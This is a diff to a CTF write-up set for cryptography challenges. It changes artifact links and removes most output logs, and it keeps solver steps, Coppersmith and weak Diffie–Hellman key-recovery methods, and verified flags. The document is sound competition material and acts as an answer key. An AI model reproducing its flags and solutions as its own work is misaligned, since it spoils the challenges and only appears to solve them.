@@ -21,7 +21,7 @@
 ## Challenge Description
 > A terminal recovered from an abandoned Cordyceps research site contains fragments of a Firefly dispatch that never reached its destination. The communication channel suffered repeated failures, leaving damaged symbols and incomplete records throughout the transmission.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/cordyceps%20transmission)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/cordyceps%20transmission/Cordyceps_Transmission.dat)
 
 ## Triage & Core Vulnerability Summary
 `Cordyceps_Transmission.dat` is a two-layer error-correction and cryptographic-chaining container: 1. **Outer `SPC9` container:** An ASCII/JSON metadata header describing 11 distinct error-correcting / channel-coding records whose concatenated decoded bytes form a hex token. That token derives a key stream (`SHA256` + `HMAC-SHA256` counter mode) used to XOR-decrypt and `zlib`-decompress an embedded 109,567-byte JSON archive. 2. **Inner 20-stage chained archive:** Eight corrupted/erased polynomial evaluation blocks over F_257 yield a 57-byte initial dispatch string.
@@ -40,8 +40,8 @@ ls -la media_1798292312106_925c7f3f.dat && file media_1798292312106_925c7f3f.dat
 
 - Screenshot: Binary Inspection (`./evidence/cordyceps-transmission/01-binary-inspection.png`)
 
-### Step 2: Parse the `SPC9` header and decode all 11 outer records (`solve_tape.py`)
-Implemented decoders for all 11 outer record types, derived the lowercase hex token, decrypted the trailing 84,260-byte ciphertext using `HMAC-SHA256` counter-mode XOR, and inflated the `zlib` payload into `recovered_payload.bin`. Relevant output:
+### Step 2: Parse the `SPC9` header and decode all 11 outer records
+Implemented decoders for all 11 outer record types, derived the lowercase hex token, decrypted the trailing 84,260-byte ciphertext using `HMAC-SHA256` counter-mode XOR, and inflated the `zlib` payload into `recovered_payload.bin`.
 
 *Script (`decrypt_archive.py`):*
 ```python
@@ -99,33 +99,10 @@ print("[+] Checksum match:", digest == expected)
 print("[+] Saved: recovered_payload.json")
 ```
 
-*Output (Step Output):*
-```text
-[0: Extended Hamming] OK: 9 bytes, max_d=1, dists=[1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1, 1]
-   [1: BCH-like cyclic] OK: 9 bytes, max_d=2, dists=[1, 1, 1, 1, 2, 1, 2, 1, 1, 2, 1]
-   [2: Binary Golay] OK: 9 bytes, max_d=3, dists=[3, 2, 2, 3, 1, 3]
-   [3: Reed Muller] OK: 9 bytes, max_d=7, dists=[5, 6, 5, 4, 5, 7, 4, 2, 1, 1, 6, 2]
-   [4: Unstructured linear] OK: 9 bytes, max_d=3, dists=[2, 2, 3, 3, 2, 2, 1, 1]
-   [5: Convolutional] OK: 18 bytes, cost=7, steps=146
-   [6: F257] n=27, k=14, t=5, required>= 24
-   [6: F257] OK: 14 bytes, errs=5
-   [7: Quaternary majority] OK: 12 bytes, max_diff=2
-   [8: Product parity tiles] OK: 12 bytes, flips=[(1, 1), (0, 0), (1, 2), (2, 3), (2, 0), (3, 3)]
-   [9: Canonical prefix] OK: 12 bytes
-   [10: Punctured parity] OK: 16 bytes
-
-   Recovered 129 bytes total.
-   Token: 1e0c6282174bf2487dbecff6bda7a8f1a667dcb8376a0231f5b236fd5500d26c8d2115560c9c2b897be02f8a93626c09b52f02e4d4509a016f0986cb094be7e315b18e8725264b5c71c5126792f01631e13548243f7528bef97a705bba559331ee3d12adf75360868b11f3887f559a7e409314e6efd0bb97e70f9ecdb95ea95272
-   Decompressed size: 109567 (expected 109567)
-   SHA256: 8ab3dcc5c6620ac22b1a7fd756e170e586fa17bc1f6ab835d7c7678522a2270a
-   Match : True
-   Saved to: recovered_payload.bin
-```
-
 - Screenshot: Container Metadata (`./evidence/cordyceps-transmission/02-container-metadata.png`)
 
-### Step 3: Recover the initial dispatch and decrypt Folio 1 (`inspect_stage1.py`)
-Inspected `recovered_payload.bin` (JSON, edition 4, 20 stages, domain `"SC"`). Filtered out `null` erasures from each of the 8 evaluation blocks over F_257, solved each degree-≤ 7 polynomial with 5 errors via Berlekamp–Welch, concatenated the coefficients, and trimmed to `dispatch_bytes = 57`. Relevant output:
+### Step 3: Recover the initial dispatch and decrypt Folio 1
+Inspected `recovered_payload.bin` (JSON, edition 4, 20 stages, domain `"SC"`). Filtered out `null` erasures from each of the 8 evaluation blocks over F_257, solved each degree-≤ 7 polynomial with 5 errors via Berlekamp–Welch, concatenated the coefficients, and trimmed to `dispatch_bytes = 57`.
 
 *Script (`verify_dispatch.py`):*
 ```python
@@ -183,25 +160,10 @@ print("[+] CRC32 match:", crc == expected)
 print("[+] Encrypted stages:", len(data["archive"]))
 ```
 
-*Output (Step Output):*
-```text
-Dispatch (57 bytes): b'DISPATCH-A836A0D8EB07744711BE21F4D29E8EC2E191732CFEA89A7B'
-   CRC32: 3267155675 (expected 3267155675), match=True
-```
-
 - Screenshot: Channel Coding Records (`./evidence/cordyceps-transmission/03-channel-coding-records.png`)
 
-### Step 4: Iteratively solve Folios 1 through 19 (`solve_folios.py`)
+### Step 4: Iteratively solve Folios 1 through 19
 Built an incremental runner `solve_folios.py` that decrypts each stage using `SHAKE256("SC" || uint32be(seq) || prev_text)` + `zlib`, executes registered solvers for the folio's two cryptograms, joins their canonical answers with `\n`, and stops whenever it encounters an unimplemented record type so its specification can be inspected and...
-
-*Output (Terminal Output 1):*
-```text
-Total len: 92750
-Header repr: b'SPC9"!\x00\x00{"format'
-Header len: 8482
-Rest len: 84260
-Rest head: c92d2f3b63721a2ff55ab2acf5739d8bd6e711aa49d921fbdd13f13146a3cb6c...
-```
 
 - Screenshot: Archive Decryption (`./evidence/cordyceps-transmission/04-archive-decryption.png`)
 
@@ -276,19 +238,6 @@ print("[+] Stage 20 decrypted successfully")
 print("[+] FLAG:", flag)
 ```
 
-*Output (Step Output):*
-```text
-=== Folio 1 (seq 1): ['Projective Alphabet', 'Interaction Ghost'] ===
-     [0] Projective Alphabet -> RUXCFG43E7RZ92MSBJMTYTK8VQQBRS4F
-     [1] Interaction Ghost -> 3,5|3,9,11,-1,12,6,-1,5|I00,I02,I04,I08,I13,I14,I17,I20,I23,I29,I38,I39,I40,I42
-   ...
-   === Folio 19 (seq 19): ['Numbered Shares', 'Mixed Radix'] ===
-     [0] Numbered Shares -> 56199,8267,13338,35950,47358,39667,58460,35393,21132,36892,25112,24605
-     [1] Mixed Radix -> 1604938689835
-
-   *** STAGE 20 TERMINAL FLAG: BYPASS_CTF{4_wh15p3r_5urv1v3d_7h3_5p0r35} ***
-```
-
 - Screenshot: Dispatch Verification (`./evidence/cordyceps-transmission/05-dispatch-verification.png`)
 - Screenshot: Final Flag (`./evidence/cordyceps-transmission/06-final-flag.png`)
 
@@ -330,20 +279,10 @@ Output:
 ls -la && mkdir -p "Ferrite_Cathedral" && unzip -l "uploaded_media_1798379781774.zip" && unzip -o "uploaded_media_1798379781774.zip" -d "Ferrite_Cathedral" && ls -la "Ferrite_Cathedral"
 ```
 
-*Output (Step Output):*
-```text
-inflating: Ferrite_Cathedral/Ferrite_Cathedral.json
-```
-
 - Screenshot: File Inspection (`./evidence/ferrite-cathedral/01-file-inspection.png`)
 
 ### Step 2: Inspect the JSON structure and `archive.control` metadata
 Confirmed 18 `bench` rows, `degree: 9`, 2 `streams`, and 61 hex-encoded `archive.entries`.
-
-*Output (Terminal Output 1):*
-```text
-inflating: Ferrite_Cathedral/Ferrite_Cathedral.json
-```
 
 - Screenshot: Archive Structure (`./evidence/ferrite-cathedral/02-archive-structure.png`)
 
@@ -461,11 +400,6 @@ with open("folio_01.json","w") as f:
     json.dump(folio,f,indent=2)
 
 print("[+] Saved folio_01.json")
-```
-
-*Output (Step Output):*
-```text
-FLAG: BYPASS_CTF{ferrite_cathedral_37dce52831380bc71f42511bdab8c12c}
 ```
 
 - Screenshot: First Folio (`./evidence/ferrite-cathedral/06-first-folio.png`)
@@ -610,12 +544,6 @@ Output:
 
 ```bash
 python3 --version && python3 -c "import numpy; print('numpy', numpy.__version__)" && which sage || true
-```
-
-*Output (Step Output):*
-```text
-Python 3.14.10
-   numpy 2.4.6
 ```
 
 - Screenshot: Instance Structure (`./evidence/firefly-archive/02-instance-structure.png`)
@@ -1048,23 +976,6 @@ if __name__ == "__main__":
     main()
 ```
 
-*Output (Step Output):*
-```text
-Processing vellum (A)...
-     d1=11, d2=12: shape=(78, 91), rank=63
-     charpoly degree = 63
-     square-free degree = 21
-     irreducible degrees = [1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2, 2]
-     Successfully extracted and verified all 21 jets!
-   Processing glass (B)...
-     d1=11, d2=12: shape=(78, 91), rank=63
-     charpoly degree = 63
-     square-free degree = 21
-     irreducible degrees = [1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2, 2]
-     Successfully extracted and verified all 21 jets!
-   Saved jets.json
-```
-
 - Screenshot: Field Parameters (`./evidence/firefly-archive/03-field-parameters.png`)
 
 ### Step 4: Recover the Cremona transformation, align charts, and decrypt (`solve_cremona.py`)
@@ -1072,27 +983,6 @@ We built `solve_cremona.py` to: - Recover the 7 lines in `vellum` and the 7 coni
 
 ```bash
 python3 firefly/solve_cremona.py
-```
-
-*Output (Step Output):*
-```text
-Finding lines in A...
-     found 7 lines in A
-   Finding conics in B...
-     rational points: 3, conjugate pairs: 9
-     rational conics found: 1
-     total conics found: 7
-     rational conics: 1, non-rational: 6
-     cubic roots in F_p: 3
-     conic intersection points (4): [(1, 0, 2032020621, 0, 1567643502, 0), (1, 0, 1665910151, 0, 1995725407, 0), (1, 0, 921527817, 0, 102000969, 0), (1, 0, 1521305260, 0, 1591444399, 0)]
-     verified base points on all 7 conics: 3
-   Applying Q o L0^{-1} to jets_b...
-     found 7 lines in B' = Q(L0^-1(B))
-   Searching over 48 Galois-equivariant line matchings for S in PGL_3(F_p)...
-   Found S in PGL_3(F_p)!
-   All 21 points and slopes match EXACTLY between archive A and pulled-back archive B!
-   MAC match: True
-   FLAG: BYPASS_CTF{second_order_descent_7497eb5d25611640406119fd7a02f154}
 ```
 
 - Screenshot: Challenge Analysis (`./evidence/firefly-archive/04-challenge-analysis.png`)
@@ -1165,7 +1055,7 @@ Systematic Cryptography analysis and verification resolved Forbidden Signal.
 ## Challenge Description
 > A courier's keybox uses RSA-1024 to wrap a radio key. During a supply raid you recovered the public modulus, the public exponent, the wrapped (encrypted) key material, and a damaged copy of the private prime p -- the top bits survived, the bottom bits did not. You do not have the whole prime. You do not need the whole prime.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/Half%20a%20key)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/Half%20a%20key/leak.json)
 
 ## Triage & Core Vulnerability Summary
 The challenge combines partial disclosure of an RSA prime with symmetric encryption. Given the upper bits of prime `p` and the RSA modulus `N = p*q`, the objective is to determine the remaining 200 bits using Coppersmith's small-root technique. After the modulus was factored, the flag ciphertext was decrypted by identifying the symmetric key derivation. The successful construction was AES-128-CTR using the first 16 bytes of the recovered prime's big-endian representation and an initial counter of zero.
@@ -1183,50 +1073,10 @@ The initial inspection produced the following terminal output: The modulus has a
 ### Step 2: Challenge Overview
 The challenge combines partial disclosure of an RSA prime with symmetric encryption. Given the upper bits of prime `p` and the RSA modulus `N = p*q`, the objective is to determine the remaining 200 bits using Coppersmith's small-root technique.
 
-*Output (cipher_search.log):*
-```text
-[+] Ciphertext length: 45
-[+] Known-prefix XOR: 966604e37a43c1f9478929
-[+] Unique candidate AES keys: 24946
-[+] Testing AES-CTR, CFB and OFB
-[+] Testing initial counters 0 and 1
-
-[+] Prefix match: CTR
-[+] Complete plaintext recovered
-[+] Mode: CTR
-[+] Counter: 0
-[+] Key: 89b6cd5edabddfc89a675210862ad7dd
-[+] Plaintext: BYPASS_CTF{c0ppersm1th_sees_th3_h4lf_y0u_h1d}
-[+] Prefix match: CFB
-[+] Prefix match: OFB
-
-[+] Key source: first 16 big-endian bytes of p
-[+] Saved cipher_recovered.json
-```
-
 - Screenshot: Partial Prime Analysis (`./evidence/half-a-key/02-partial-prime-analysis.png`)
 
 ### Step 3: Initial Observations
 The initial inspection produced the following terminal output: The modulus has a bit length of 1023 (consistent with a modulus generated from two 512-bit primes), and `p_high_bits_known` has 512 bits.
-
-*Output (rsa_recovery.log):*
-```text
-[+] Coppersmith small-root attack
-[+] Lattice parameters: m=4, t=4
-[+] Lattice dimensions: 8 x 8
-[+] Running LLL reduction...
-[+] LLL reduction completed
-[+] Searching polynomial roots...
-
-[+] Small root recovered!
-[+] Missing bits x = 614536646317710055448007604011020257642502632855452107806323
-[+] p = 7212671156148854390667666473692023028287141217499783485378228203843011996401424340187910658974795104993055376879863324909536799760528032372841936910161523
-[+] q = 9597310277644294605369627293700357909280038800007026412245713021451478126083150297220683490628224582372949131288515376852952526656255410359977719912587069
-[+] p * q == N: True
-[+] Both factors prime: True
-[+] RSA private exponent recovered
-[+] Saved rsa_recovered.json
-```
 
 - Screenshot: Coppersmith Factorization (`./evidence/half-a-key/03-coppersmith-factorization.png`)
 
@@ -1362,7 +1212,7 @@ Deterministic verification across all Cryptography stages recovered Half a Key.
 ## Challenge Description
 > A Firefly researcher left Marlene a notebook filled with field measurements and partially damaged mathematical records. Some observations are consistent while others seem to have been deliberately obscured. The last note was protected by the results of the earlier experiments, leaving its contents hidden after the laboratory was abandoned.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/marlene%27s%20ledger)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/marlene%27s%20ledger/Marlenes_Ledger.json)
 
 ## Triage & Core Vulnerability Summary
 The challenge is a sequential chain of 1 calibration stage plus 23 mathematical/cryptographic field notes guarding a 24th final page containing the flag. Every page is encrypted with a keystream derived from the exact canonical answer of the preceding record. Because each decrypted page is validated against its declared SHA-256 digest before advancing, any error immediately halts the chain and every solved step is cryptographically verified.
@@ -1375,38 +1225,16 @@ The challenge is a sequential chain of 1 calibration stage plus 23 mathematical/
 ### Step 1: Serialized the compact ASCII JSON array and computed its SHA-256 digest
 Step 2: Recover and Verify Page 1 Base64 Framing
 
-*Output (Step Output):*
-```text
-Compact: [[[97,131,32,256,22,196],[122,197,201,254,231,184],[20,11,114,253,60,250],[134,251,138,8,246,208]],[[56577,2498,16265,103,62389,62203,61280],[4,6,8,12,13]],12888184656,[0,1,2,3,10,11]]
-   Token:   f7ddea4dabbab952353ab272d44057c3f9c67275041c56f4ec23fd01524f3cc2
-```
-
 - Screenshot: Challenge Inspection (`./evidence/marlene-s-ledger/01-challenge-inspection.png`)
 
 ### Step 2: Running `solve_cal.py` initially raised `binascii.Error: Incorrect padding` on Page 1.
-*Output (Terminal Output 1):*
-```text
-[[97, 131, 32, 256, 22, 196], [122, 197, 201, 254, 231, 184], [20, 11, 114, 253, 60, 250], [134, 251, 138, 8, 246, 208]]
-```
-
 - Screenshot: Calibration Recovery (`./evidence/marlene-s-ledger/02-calibration-recovery.png`)
 
 ### Step 3: Checking lengths of all 24 pages showed only Page 1 had length not divisible by 4 (`2335`, ending in `LpdBY/`).
-*Output (Terminal Output 2):*
-```text
-[[56577, 2498, 16265, 103, 62389, 62203, 61280], [4, 6, 8, 12, 13]]
-```
-
 - Screenshot: First Note Recovery (`./evidence/marlene-s-ledger/03-first-note-recovery.png`)
 
 ### Step 4: Padding Page 1 with `=` yielded a valid zlib prefix (`78da75586b73d436`) but failed at compressed byte `348` (`~b64 index 464`), after partially inflating
 `{"note":1,"description":"A fictional six-channel encoder works over the field on the calibration card...`
-
-*Output (Terminal Output 5):*
-```text
-Compact: [[[97,131,32,256,22,196],[122,197,201,254,231,184],[20,11,114,253,60,250],[134,251,138,8,246,208]],[[56577,2498,16265,103,62389,62203,61280],[4,6,8,12,13]],12888184656,[0,1,2,3,10,11]]
-   Token:   f7ddea4dabbab952353ab272d44057c3f9c67275041c56f4ec23fd01524f3cc2
-```
 
 - Screenshot: Final Flag (`./evidence/marlene-s-ledger/04-final-flag.png`)
 
@@ -1449,15 +1277,6 @@ print("[+] Base64 decoding: PASS")
 print("[+] Repaired ledger.json saved")
 ```
 
-*Output (Step Output):*
-```text
-Bad probes: 17/100
-ANSWER 23: KRKP5X477YEB2SWGB23BYDUQUNY4TSU5RATZ6J5AZKXCDW4M
-
-=== FLAG (PAGE 24) ===
-BYPASS_CTF{m3rcy_w45_n3v3r_4_num83r}
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{m3rcy_w45_n3v3r_4_num83r}
@@ -1496,34 +1315,6 @@ This challenge uses a weak Diffie–Hellman configuration. Given a prime modulus
 
 ### Step 2: Initial Observations
 The challenge explicitly hints that the modulus was reused and insufficiently checked. The supplied modulus has 525 bits, the generator is 2, and the ciphertext contains 48 bytes.
-
-*Output (solver-output.txt):*
-```text
-================================================================
-BYPASS CTF 2026 | number station | 200 points
-Independent solver reconstruction
-================================================================
-[+] Verified factor product: p - 1
-[+] Generator order: p - 1
-[*] Recovering subgroup logarithms...
-[+] Verified subgroup logarithms: 17/17
-[+] CRT reconstruction successful
-[+] Private exponent:
-21780433637965628836084848596627405323855816698082972782865722890555319278921894231822207972962053786162564535038237524613241337666954674896953392010511879556
-[+] Exponent size: 523 bits
-[+] Verification g^a mod p == A: True
-[+] Serialization: minimal big-endian
-[+] Serialized length: 66 bytes
-[+] AES-128 key: 1aa3de70b844f18354efe63720e61d67
-[+] Initial CTR counter: 0
-[+] Ciphertext length: 48 bytes
-[+] Decryption successful
-================================================================
-FLAG: BYPASS_CTF{sm00th_ord3rs_sp1ll_th3_wh0le_s3cr3t}
-================================================================
-Elapsed: 2.01 seconds
-Numerical evidence: reconstruction-results.json
-```
 
 - Screenshot: Group Order Factorization (`./evidence/number-station/02-group-order-factorization.png`)
 
@@ -1803,7 +1594,7 @@ Deterministic verification across all Cryptography stages recovered Number Stati
 ## Challenge Description
 > The Fireflies concealed the results of a failed expedition in the records of an isolated research facility. Years later, the archive has resurfaced.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/obisidian%20lattice)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/obisidian%20lattice/Obsidian_Lattice.json)
 
 ## Triage & Core Vulnerability Summary
 `Obsidian_Lattice.json` encodes a **55-entry chained encrypted archive** (`archive.entries`, 1-based sequence numbers `1..55`). Each entry is encrypted using a stream cipher keyed by the domain tag `"OL"`, the big-endian 32-bit sequence number, and the previous entry's plaintext output, then compressed with `zlib`. The challenge proceeds in two major phases: 1.
@@ -1827,47 +1618,18 @@ mkdir -p "obsidian" && \
 ### Step 2: Recover the prime modulus p
 Pairwise GCD of `a*b + c - r` over `bench` produced `65539` with frequency `66`: 15 of 18 bench rows satisfied `(a*b + c) % 65539 == r` (corrupted rows: `0`, `6`, `12`).
 
-*Output (Step Output):*
-```text
-max value in bench: 63402
-   Pairwise gcds > max_v: [(65539, 66), (262156, 15), (196617, 5), (131078, 4), ...]
-   p = 65539, is_prime = True
-```
-
 - Screenshot: Modulus Recovery (`./evidence/obsidian-lattice/02-modulus-recovery.png`)
 
 ### Step 3: Recover affine export and tag calibrations
 Tested linear models over subsets of calibration rows modulo `65539`:
-
-*Output (Step Output):*
-```text
-Stream 0: export = 29412 + 5787*y (11/13);  tag = 15766 + 28084*x (12/13)
-   Stream 1: export = 18135 + 57495*y (11/13); tag = 5544  + 11323*x (12/13)
-```
 
 - Screenshot: Flag Recovery (`./evidence/obsidian-lattice/03-flag-recovery.png`)
 
 ### Step 4: Interpolate S(x), R(x) with RANSAC and factor into P(x), Q(x)
 Recovered degree-9 `S(x)` and degree-18 `R(x)` for both streams (each with `37/44` inliers): Computing W = sqrtS^2 - 4R pmod65539 and extracting (S pm W)/2 yielded the 57-byte dispatch string and verified its CRC32:
 
-*Output (Step Output):*
-```text
-Stream 0:
-     S(x) = [18030, 35466, 38278, 33672, 33913, 28522, 30318, 30332, 35192, 26747]
-     R(x) = [41376, 34107, 44339, 52532, 45296, 61381, 20797, 29912, 47508, 42420, 62227, 15355, 64378, 36321, 55772, 25739, 39897, 5662, 63399]
-   Stream 1:
-     S(x) = [242, 24519, 49615, 53021, 22170, 13739, 52687, 2047, 40799, 3073]
-     R(x) = [13721, 444, 59069, 21883, 44588, 57015, 7552, 11333, 26475, 41596, 65325, 48857, 7525, 22456, 27518, 38142, 32571, 18735, 15519]
-```
-
 ### Step 5: Decrypt Folio 1 and iteratively build `solve.py` through Folio 54
 Built `solve.py` (6,566 lines total) with one solver per cryptogram record type, verifying each step by decrypting and zlib-inflating the subsequent folio. Progress was cached in `cache.json` after Folio 26 so later runs resumed cleanly.
-
-*Output (solver-output.txt):*
-```text
-=== FINAL (seq 55) ===
-BYPASS_CTF{obsidian_lattice_585116ffe1087faf5185db9c00b2f23a}
-```
 
 ### Step 6: Decrypt final entry (`seq 55`)
 Running the completed solver produced:
@@ -1876,21 +1638,6 @@ Running the completed solver produced:
 mkdir -p "obsidian" && \
    unzip -o "media_1798378753569_2c312f86.zip" \
      -d "obsidian"
-```
-
-*Output (Step Output):*
-```text
-[folio 47] OK (2 cryptograms)
-   [folio 48] OK (2 cryptograms)
-   [folio 49] OK (2 cryptograms)
-   [folio 50] OK (2 cryptograms)
-   [folio 51] OK (2 cryptograms)
-   [folio 52] OK (2 cryptograms)
-   [folio 53] OK (2 cryptograms)
-   [folio 54] OK (2 cryptograms)
-
-   === FINAL (seq 55) ===
-   BYPASS_CTF{obsidian_lattice_585116ffe1087faf5185db9c00b2f23a}
 ```
 
 ## Verified Flag
@@ -1928,37 +1675,6 @@ PALIMPSEST is a stateful wheel-cipher reconstruction challenge. The machine's pu
 - Screenshot: Challenge Inspection (`./evidence/palimpsest/01-challenge-inspection.png`)
 
 ### Step 2: Initialize the selector to wheel `7`.
-*Output (solver-output.txt):*
-```text
-R1 ciphertext and per-press windows OK
-R2 ciphertext and per-press windows OK
-R3 ciphertext and per-press windows OK
-R4 ciphertext and per-press windows OK
-R5 ciphertext and per-press windows OK
-R6 ciphertext and per-press windows OK
-R7 ciphertext and per-press windows OK
-R8 ciphertext and per-press windows OK
-R9 ciphertext and per-press windows OK
-R10 ciphertext and per-press windows OK
-R11 ciphertext and per-press windows OK
-R12 ciphertext and per-press windows OK
-R13 ciphertext and per-press windows OK
-R14 ciphertext and per-press windows OK
-S1 ciphertext and word-end windows OK
-S2 ciphertext and word-end windows OK
-S3 ciphertext and word-end windows OK
-S4 ciphertext and word-end windows OK
-S5 ciphertext and word-end windows OK
-S6 ciphertext and word-end windows OK
-S7 ciphertext and word-end windows OK
-All 14 calibration records and 7 samples verified
-Target plaintext: WBRBCZARZGIIEJVULRSXDDFPSNKEJYGXLKRGODGNBVJFIZPH
-Final windows: 10,14,17,14,6,25,9,15,4,17
-AES key: cf5a01829d3798f5aa400ffe779433dd11a128ddff99298025cd948fa9ddac7d
-GCM authentication: verified
-BYPASS_CTF{the_quill_remembers_which_way_it_last_turned}
-```
-
 - Screenshot: Stepping Validation (`./evidence/palimpsest/02-stepping-validation.png`)
 
 ### Step 3: Choose the starting wheel using `(plaintext_value + windows[selector]) % 10`.
@@ -2037,7 +1753,7 @@ Deterministic verification across all Cryptography stages recovered Palimpsest.
 ## Challenge Description
 > 150 In the final days of the Firefly hospital, a researcher concealed a confidential report inside an unusual laboratory notebook. The surviving pages contain mathematical observations that appear unrelated, yet each experiment was part of a deliberate sequence.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/salt%20lake%20cipher)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/salt%20lake%20cipher/Salt_Lake_Cipher.json)
 
 ## Triage & Core Vulnerability Summary
 `Salt Lake Cipher` is a three-stage chained cryptanalytic puzzle: 1. **Stage 1 — Outer Laboratory Notebook (`A01`–`A44` → Page 45):** 44 sequential mathematical/cryptanalytic puzzles encrypted under an HMAC-SHA256 counter-mode stream cipher. Each page's key is `SHA256(canonical_json(prev_result))`. Page 45 reveals an ASCII archive token used to decrypt and zlib-inflate `sealed_archive` into `Salt Lake Cipher.json` (106,681 bytes). 2.
@@ -2048,45 +1764,20 @@ Inspecting `media_1798292281281_f29710e7.json` revealed: - Top-level keys: `['ti
 
 ## Chronological Investigation & Execution
 ### Step 1: Solve `A01` and decrypt Page 2
-*Output (Step Output):*
-```text
-A01 result: [1, 241, 173, 170, 190, 15, 158, 128, 150]
-```
-
 - Screenshot: Challenge Inspection (`./evidence/salt-lake-cipher/01-challenge-inspection.png`)
 
 ### Step 2: Recover Page 45 token and restore `Salt Lake Cipher.json`
 Both byte length (`106681`) and SHA-256 (`2c8cbca4cab5f540c05d92cd1369e8055dec0e80f2334189f180895989cfa0db`) matched `sealed_archive.descriptor`. Stage 2 — FC9 Instrument Dispatch Recovery
-
-*Output (Step Output):*
-```text
-[+] Solved 44 A44 (Rank-one residual fingerprint)
-
-   [!!!] PAGE 45 TOKEN: '168da72a4b6efa03db08f3aa2f702b6edb52bb6542a130f52df0eb9a2c4a1c61'
-   [!!!] Wrote archive to Salt Lake Cipher.json (106681 bytes)
-```
 
 - Screenshot: Outer Archive Restoration (`./evidence/salt-lake-cipher/02-outer-archive-restoration.png`)
 
 ### Step 3: Calibrate `export(y)` and `tag(x)` for both streams via RANSAC mod `65539`
 - Stream 0: `export = 37961*y + 6369` (12/13 inliers), `tag = 45001*x + 41849` (11/13 inliers) - Stream 1: `export = 21037*y + 41746` (11/13 inliers), `tag = 44587*x + 60727` (12/13 inliers)
 
-*Output (inner-solver-output.txt):*
-```text
-[!!!] FOLIO 19 (TERMINAL FLAG):
-BYPASS_CTF{7h3_7ru7h_5urv1v35_7h3_f1r3}
-```
-
 - Screenshot: Fc9 Dispatch Verification (`./evidence/salt-lake-cipher/03-fc9-dispatch-verification.png`)
 
 ### Step 4: Recover S(x) and M(x) via Berlekamp–Welch (`e=7` errors each)
 - Stream 0: `S(x)` degree 9 (7 errors), `M(x)` degree 18 (7 errors) - Stream 1: `S(x)` degree 9 (7 errors), `M(x)` degree 18 (7 errors)
-
-*Output (outer-solver-output.txt):*
-```text
-[!!!] PAGE 45 TOKEN: '168da72a4b6efa03db08f3aa2f702b6edb52bb6542a130f52df0eb9a2c4a1c61'
-[!!!] Wrote archive to Salt Lake Cipher.json (106681 bytes)
-```
 
 - Screenshot: Flag Recovery (`./evidence/salt-lake-cipher/04-flag-recovery.png`)
 
@@ -2276,12 +1967,6 @@ def solve_A01(obs):
     raise ValueError("A01 not solved")
 ```
 
-*Output (Step Output):*
-```text
-s0Q+s0P+s1P+s1Q: len=57, crc_ok=True, pay=b'DISPATCH-7273EA76C863A0149C0EB719A07BD38D95FB37F7FB16FD30'
-   next 4 bytes crc? b802fd72 expected: b802fd72
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{7h3_7ru7h_5urv1v35_7h3_f1r3}
@@ -2452,12 +2137,6 @@ if __name__ == "__main__":
     print(json.dumps(generate(os.environ["FLAG"].encode()), separators=(",", ":")))
 ```
 
-*Output (alignment.log):*
-```text
-Found on attempt 0: matches=64, m=(783500840, 85455626, 1331284604, 712215834)
-Found on attempt 0: matches=64, m=(1339979995, 1549491066, 139724000, 2079785344)
-```
-
 - Screenshot: Receipt Analysis (`./evidence/the-last-ration/02.1-receipt-analysis.png`)
 - Screenshot: Receipt Analysis (`./evidence/the-last-ration/02.2-receipt-analysis.png`)
 
@@ -2583,7 +2262,7 @@ Deterministic verification across all Cryptography stages recovered The Last Rat
 ## Challenge Description
 > After the outbreak, the relay operators abandoned their last communication station. Ten damaged transmission exposures remain in a recovered recording. Their order has been lost, some orientations are uncertain, and most of their symbols are missing. The archive preserves one final encrypted transmission.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/shifting%20transmission)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Cryptography/shifting%20transmission/The_Shifting_Transmission.avi)
 
 ## Triage & Core Vulnerability Summary
 The challenge provides a 65-second Motion JPEG AVI video containing an intro sequence, protocol instructions, ten damaged 5×5 cipher plates ("exposures"), and a 40-character encrypted message. Eight of the ten exposures represent genuine states of a single 5×5 keyed alphabet (`I` and `J` merged as `I`) undergoing a fixed sequence of adjacent row swaps; two exposures are corrupted decoys, and several plates lack an orientation marker.
@@ -2600,12 +2279,6 @@ To rule out audio tracks, hidden streams, or trailing appended data, we ran `ffp
 ffprobe -v quiet -print_format json -show_format -show_streams The_Shifting_Transmission.avi
 ```
 
-*Output (Step Output):*
-```text
-RIFF: b'RIFF' declared_size: 45707206 total_file: 45707214 form: b'AVI '
-   diff: 0
-```
-
 - Screenshot: Video Inspection (`./evidence/the-shifting-transmission/01-video-inspection.png`)
 
 ### Step 2: Extracted all 780 frames and segmented static scenes.
@@ -2617,82 +2290,16 @@ mkdir -p frames && \
    ls frames | wc -l
 ```
 
-*Output (Step Output):*
-```text
-seg 00: f001-f042 ( 42 frames,  3.50s) mean= 28.5
-   seg 01: f043-f132 ( 90 frames,  7.50s) mean= 30.8
-   seg 02: f133-f216 ( 84 frames,  7.00s) mean= 30.4
-   seg 03: f217-f218 (  2 frames,  0.17s) mean= 10.5
-   seg 04: f219-f249 ( 31 frames,  2.58s) mean= 30.4
-   seg 05: f250-f251 (  2 frames,  0.17s) mean= 10.5
-   seg 06: f252-f294 ( 43 frames,  3.58s) mean= 29.7
-   seg 07: f295-f296 (  2 frames,  0.17s) mean= 10.5
